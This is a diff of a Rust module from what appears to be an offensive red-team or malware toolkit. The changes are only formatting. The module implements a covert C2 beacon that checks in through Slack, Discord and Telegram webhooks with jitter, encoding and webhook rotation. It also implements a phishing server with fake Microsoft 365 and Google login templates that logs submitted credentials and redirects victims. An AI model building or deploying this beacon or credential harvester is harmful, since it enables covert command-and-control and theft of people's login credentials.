@@ -20,12 +20,12 @@
 //! Tüm HTTP istekleri raw TCP ile oluşturulur; TLS beacon'ın transport layer'ı
 //! tarafından yönetilir.
 
+use crate::upk::{self, Value};
 use std::collections::BTreeMap;
 use std::io::{Read, Write};
 use std::net::{TcpListener, TcpStream};
 use std::thread;
 use std::time::{SystemTime, UNIX_EPOCH};
-use crate::upk::{self, Value};
 
 /// A LOTL C2 channel: the beacon checks in via a third-party webhook.
 #[derive(Debug, Clone)]
@@ -50,7 +50,9 @@ pub struct LOTLBeacon {
 impl Default for LOTLBeacon {
     fn default() -> Self {
         Self {
-            channel: LotlChannel::Slack { webhook_url: String::new() },
+            channel: LotlChannel::Slack {
+                webhook_url: String::new(),
+            },
             checkin_interval_secs: 300,
             jitter_secs: 60,
             last_checkin: None,
@@ -257,7 +259,10 @@ fn hostname() -> String {
 
 /// Escape a string for JSON.
 fn escape_json(s: &str) -> String {
-    s.replace('\\', "\\\\").replace('"', "\\\"").replace('\n', "\\n").replace('\r', "\\r")
+    s.replace('\\', "\\\\")
+        .replace('"', "\\\"")
+        .replace('\n', "\\n")
+        .replace('\r', "\\r")
 }
 
 /// Minimal HTTP POST over raw HTTPS (TLS handled by beacon's transport layer
@@ -307,19 +312,26 @@ fn xor_encode(input: &str, key: u8) -> String {
 
 /// ROT13 encode.
 fn rot13_encode(input: &str) -> String {
-    input.chars().map(|c| {
-        if c.is_ascii_alphabetic() {
-            let base = if c.is_ascii_lowercase() { b'a' } else { b'A' };
-            let offset = (c as u8 - base + 13) % 26;
-            (base + offset) as char
-        } else {
-            c
-        }
-    }).collect()
+    input
+        .chars()
+        .map(|c| {
+            if c.is_ascii_alphabetic() {
+                let base = if c.is_ascii_lowercase() { b'a' } else { b'A' };
+                let offset = (c as u8 - base + 13) % 26;
+                (base + offset) as char
+            } else {
+                c
+            }
+        })
+        .collect()
 }
 
 /// Serve one HTTP connection for the phishing server.
-fn handle_phish_conn(mut stream: TcpStream, log_path: &std::path::Path, template: PhishingTemplate) {
+fn handle_phish_conn(
+    mut stream: TcpStream,
+    log_path: &std::path::Path,
+    template: PhishingTemplate,
+) {
     let mut buf = [0u8; 4096];
     let n = match stream.read(&mut buf) {
         Ok(n) => n,
@@ -335,7 +347,10 @@ fn handle_phish_conn(mut stream: TcpStream, log_path: &std::path::Path, template
                 .open(log_path)
                 .and_then(|mut f| f.write_all(format!("{form}\n").as_bytes()));
         }
-        ("302 Found", "Location: https://account.microsoft.com/\r\n\r\n".to_string())
+        (
+            "302 Found",
+            "Location: https://account.microsoft.com/\r\n\r\n".to_string(),
+        )
     } else {
         ("200 OK", template.html())
     };
@@ -359,13 +374,28 @@ pub fn lotl_slack(args: &Value) -> Result<(String, Vec<(&'static str, Value)>), 
         BeaconEncoding::Plain
     };
     let beacon = LOTLBeacon {
-        channel: LotlChannel::Slack { webhook_url: webhook.to_string() },
+        channel: LotlChannel::Slack {
+            webhook_url: webhook.to_string(),
+        },
         encoding,
         ..Default::default()
     };
     let encoded = beacon.encode_payload(&payload);
     let result = slack_checkin(&webhook, &encoded)?;
-    Ok((result, vec![("channel", upk::s("slack")), ("encoding", upk::s(if matches!(encoding, BeaconEncoding::Base64) { "base64" } else { "plain" }))]))
+    Ok((
+        result,
+        vec![
+            ("channel", upk::s("slack")),
+            (
+                "encoding",
+                upk::s(if matches!(encoding, BeaconEncoding::Base64) {
+                    "base64"
+                } else {
+                    "plain"
+                }),
+            ),
+        ],
+    ))
 }
 
 /// Task entry point: `lotl.discord` — check in via Discord webhook.
@@ -408,22 +438,31 @@ pub fn lotl_beacon_task(args: &Value) -> Result<(String, Vec<(&'static str, Valu
             if webhook.is_empty() {
                 return Err("lotl.beacon with channel=slack needs args.webhook".to_string());
             }
-            LotlChannel::Slack { webhook_url: webhook.to_string() }
+            LotlChannel::Slack {
+                webhook_url: webhook.to_string(),
+            }
         }
         "discord" => {
             let webhook = args.str_or("webhook", "");
             if webhook.is_empty() {
                 return Err("lotl.beacon with channel=discord needs args.webhook".to_string());
             }
-            LotlChannel::Discord { webhook_url: webhook.to_string() }
+            LotlChannel::Discord {
+                webhook_url: webhook.to_string(),
+            }
         }
         "telegram" => {
             let token = args.str_or("token", "");
             let chat = args.str_or("chat", "");
             if token.is_empty() || chat.is_empty() {
-                return Err("lotl.beacon with channel=telegram needs args.token and args.chat".to_string());
+                return Err(
+                    "lotl.beacon with channel=telegram needs args.token and args.chat".to_string(),
+                );
             }
-            LotlChannel::Telegram { bot_token: token.to_string(), chat_id: chat.to_string() }
+            LotlChannel::Telegram {
+                bot_token: token.to_string(),
+                chat_id: chat.to_string(),
+            }
         }
         _ => return Err(format!("unknown lotl channel: {channel_type}")),
     };
@@ -502,7 +541,8 @@ pub fn lotl_status(_args: &Value) -> Result<(String, Vec<(&'static str, Value)>)
         Use lotl.slack/lotl.discord/lotl.telegram with a webhook URL.\n\
         Use lotl.beacon to create a managed beacon session.\n\
         Use lotl.rotate to rotate webhook URLs.\n\
-        Use phish.server to start a credential harvester.\n".to_string();
+        Use phish.server to start a credential harvester.\n"
+        .to_string();
     Ok((out, vec![("channels", upk::u(3))]))
 }
 
@@ -582,7 +622,10 @@ mod tests {
     #[test]
     fn lotl_slack_with_webhook() {
         let mut fields = BTreeMap::new();
-        fields.insert("webhook".to_string(), upk::s("https://hooks.slack.com/test"));
+        fields.insert(
+            "webhook".to_string(),
+            upk::s("https://hooks.slack.com/test"),
+        );
         fields.insert("payload".to_string(), upk::s("heartbeat"));
         let args = Value::Map(fields);
         let result = lotl_slack(&args);
@@ -594,7 +637,10 @@ mod tests {
     #[test]
     fn lotl_slack_base64_encoding() {
         let mut fields = BTreeMap::new();
-        fields.insert("webhook".to_string(), upk::s("https://hooks.slack.com/test"));
+        fields.insert(
+            "webhook".to_string(),
+            upk::s("https://hooks.slack.com/test"),
+        );
         fields.insert("payload".to_string(), upk::s("test"));
         fields.insert("encoding".to_string(), upk::s("base64"));
         let args = Value::Map(fields);
@@ -631,7 +677,10 @@ mod tests {
     fn lotl_beacon_task_slack() {
         let mut fields = BTreeMap::new();
         fields.insert("channel".to_string(), upk::s("slack"));
-        fields.insert("webhook".to_string(), upk::s("https://hooks.slack.com/test"));
+        fields.insert(
+            "webhook".to_string(),
+            upk::s("https://hooks.slack.com/test"),
+        );
         fields.insert("interval".to_string(), upk::u(120));
         fields.insert("jitter".to_string(), upk::u(30));
         fields.insert("encoding".to_string(), upk::s("base64"));
@@ -654,7 +703,10 @@ mod tests {
     #[test]
     fn lotl_rotate_task_rotates() {
         let mut fields = BTreeMap::new();
-        fields.insert("urls".to_string(), upk::s("https://hook1.com,https://hook2.com,https://hook3.com"));
+        fields.insert(
+            "urls".to_string(),
+            upk::s("https://hook1.com,https://hook2.com,https://hook3.com"),
+        );
         let args = Value::Map(fields);
         let result = lotl_rotate_task(&args).unwrap();
         let (_, extra) = result;
@@ -700,7 +752,9 @@ mod tests {
         assert!(PhishingTemplate::Microsoft365.html().contains("form"));
         assert!(PhishingTemplate::Google.html().contains("form"));
         assert!(PhishingTemplate::Generic.html().contains("form"));
-        assert!(PhishingTemplate::Microsoft365.html().contains("Microsoft 365"));
+        assert!(PhishingTemplate::Microsoft365
+            .html()
+            .contains("Microsoft 365"));
         assert!(PhishingTemplate::Google.html().contains("Google"));
     }
 
@@ -730,13 +784,17 @@ mod tests {
 
     #[test]
     fn beacon_should_checkin_initial() {
-        let beacon = LOTLBeacon::new(LotlChannel::Slack { webhook_url: "https://hook.test".to_string() });
+        let beacon = LOTLBeacon::new(LotlChannel::Slack {
+            webhook_url: "https://hook.test".to_string(),
+        });
         assert!(beacon.should_checkin());
     }
 
     #[test]
     fn beacon_record_checkin() {
-        let mut beacon = LOTLBeacon::new(LotlChannel::Slack { webhook_url: "https://hook.test".to_string() });
+        let mut beacon = LOTLBeacon::new(LotlChannel::Slack {
+            webhook_url: "https://hook.test".to_string(),
+        });
         assert!(beacon.should_checkin());
         beacon.record_checkin();
         assert!(!beacon.should_checkin()); // immediately after, interval not elapsed
